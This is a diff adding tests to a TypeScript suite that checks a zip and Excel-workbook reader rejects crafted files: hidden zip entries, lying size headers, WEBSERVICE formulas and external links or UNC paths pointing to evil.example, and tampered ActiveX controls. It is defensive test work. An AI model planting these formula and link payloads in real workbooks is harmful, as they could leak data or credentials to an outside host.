@@ -52,6 +52,31 @@ describe('crafted zip files', () => {
     expect(() => readZipDirectory(twice)).toThrow('damaged');
     expect(() => readZipDirectory(Buffer.concat([Buffer.from('x'), bytes]))).toThrow('damaged');
   });
+  it('refuses bytes no entry accounts for, and headers that disagree', async () => {
+    const bytes = await zipped({ 'a.xml': '1', 'b.xml': '2' });
+    expect(readZipDirectory(bytes)).toHaveLength(2);
+    const end = bytes.length - 22;
+    const start = bytes.readUInt32LE(end + 16);
+    // A whole hidden entry in front, with every position moved to match.
+    const hidden = (await zipped({ 'c.xml': '3' })).subarray(0, 30);
+    const moved = Buffer.concat([hidden, bytes]);
+    moved.writeUInt32LE(start + hidden.length, hidden.length + end + 16);
+    for (let at = hidden.length + start; at < hidden.length + end;) {
+      moved.writeUInt32LE(moved.readUInt32LE(at + 42) + hidden.length, at + 42);
+      at += 46 + moved.readUInt16LE(at + 28);
+    }
+    expect(() => readZipDirectory(moved)).toThrow('damaged');
+    expect(() => readZipDirectory(Buffer.concat([bytes, Buffer.from('x')]))).toThrow('damaged');
+    const method = Buffer.from(bytes);
+    method.writeUInt16LE(0, 8);
+    expect(() => readZipDirectory(method)).toThrow('damaged');
+    const size = Buffer.from(bytes);
+    size.writeUInt32LE(9999, 18);
+    expect(() => readZipDirectory(size)).toThrow('damaged');
+    const streamed = new JSZip().file('a.xml', '1');
+    const following = await streamed.generateAsync({ type: 'nodebuffer', streamFiles: true });
+    expect(readZipDirectory(following)).toHaveLength(1);
+  });
   it('measures what a file really unpacks to', async () => {
     const bytes = await zipped({ 'a.xml': ' '.repeat(2_000_000) });
     const at = bytes.lastIndexOf('PK\x01\x02', bytes.length, 'latin1');
@@ -68,6 +93,8 @@ describe('crafted zip files', () => {
     await expect(assertUnpacksWithin(bytes, limits)).rejects.toThrow('damaged');
     const named = await zipped({ 'word/document.bin': `\n<a>${' '.repeat(2_000_000)}</a>` });
     await expect(assertUnpacksWithin(named, limits)).rejects.toThrow('too large');
+    const spaced = await zipped({ 'word/document.bin': `${' '.repeat(2_000_000)}<a/>` });
+    await expect(assertUnpacksWithin(spaced, limits)).rejects.toThrow('too large');
     const picture = await zipped({ 'word/media/a.png': '\x89PNG'.padEnd(2_000_000) });
     await expect(assertUnpacksWithin(picture, limits)).resolves.toBeUndefined();
   });
@@ -149,9 +176,23 @@ describe('active content in an annual return workbook', () => {
       '<![CDATA[WEBSERVICE("https://evil.example/")]]>',
       'WEB<!-- -->SERVICE("https://evil.example/")',
       'WEB<b/>SERVICE("https://evil.example/")',
+      "'\\\\evil.example\\share\\[x.xlsx]Sheet1'!A1",
+      "'https://evil.example/[x.xlsx]Sheet1'!A1",
     ])
       expect(() => readFilingInfo(replace(sheet, cell(formula))), formula).toThrow(refused);
     expect(() => readFilingInfo(replace(sheet, cell('SUM(A1:A2)')))).not.toThrow();
+    expect(() => readFilingInfo(replace(sheet, cell('[1]Sheet1!A1')))).not.toThrow();
+    for (const open of ['<f a="/>">', "<f a='/>'>", '<é:f a="/>">'])
+      expect(() =>
+        readFilingInfo(
+          replace(sheet, (xml) =>
+            xml.replace(
+              '</worksheet>',
+              `${open}WEBSERVICE("https://evil.example/")</f></worksheet>`,
+            ),
+          ),
+        ),
+      ).toThrow(refused);
     const link = 'xl/externalLinks/externalLink1.xml';
     for (const change of [
       (xml: string) => xml.replace('</externalLink>', '<x:ddeLink/></externalLink>'),
@@ -159,6 +200,55 @@ describe('active content in an annual return workbook', () => {
       (xml: string) => xml.replace(/\?>/, '?><!DOCTYPE a>'),
     ])
       expect(() => readFilingInfo(replace(link, change))).toThrow(refused);
+  });
+});
+
+describe('controls, links and pictures in an annual return workbook', () => {
+  const refused = 'contains macros or embedded objects';
+  const changed = (name: string, change: (xml: string) => string) => {
+    const pkg = readPackage(blank);
+    const entry = pkg.entries.find((e) => e.name === name)!;
+    const text = readText(pkg, name);
+    entry.data = Buffer.from(change(text));
+    expect(entry.data.toString()).not.toBe(text);
+    return () => readFilingInfo(writePackage(pkg));
+  };
+  const other = '{00000000-0000-0000-0000-000000000001}';
+  const uri = 'http://schemas.microsoft.com/office/2006/activeX';
+  it('refuses a second control, or one under another prefix', () => {
+    const control = 'xl/activeX/activeX1.xml';
+    for (const change of [
+      (xml: string) =>
+        xml.replace('<ax:ocx', `<x:ocx xmlns:x="${uri}" x:classid="${other}"><ax:ocx`) + '</x:ocx>',
+      (xml: string) => xml + `<ax:ocx ax:classid="${other}"/>`,
+      (xml: string) => xml.replace('<ax:ocx', `<ax:ocx x:classid="${other}"`),
+      (xml: string) => xml.replace(uri, 'http://other.example/'),
+    ])
+      expect(changed(control, change)).toThrow(refused);
+  });
+  it('refuses a link to another computer behind a space or a second encoding', () => {
+    const rels = 'xl/externalLinks/_rels/externalLink1.xml.rels';
+    const book = 'CMA%20_FVTPL%20I-file.xlsx';
+    for (const target of [
+      ` https://evil.example/${book}`,
+      `%20//evil.example/share/${book}`,
+      `%252F%252Fevil.example/share/${book}`,
+      `x/https://evil.example/${book}`,
+      `file:///c://evil.example:80/${book}`,
+    ])
+      expect(
+        changed(rels, (xml) => xml.replace(/Target="[^"]*"/, `Target="${target}"`)),
+        target,
+      ).toThrow(refused);
+    expect(
+      changed(rels, (xml) => xml.replace(/Target="[^"]*"/, `Target="file:///C:/a/${book}"`)),
+    ).not.toThrow();
+  });
+  it('refuses a picture that unpacks to more than it says', () => {
+    const pkg = readPackage(blank);
+    const picture = pkg.entries.find((e) => e.name.startsWith('xl/media/'))!;
+    picture.size = 100;
+    expect(() => readFilingInfo(writePackage(pkg))).toThrow();
   });
 });
 
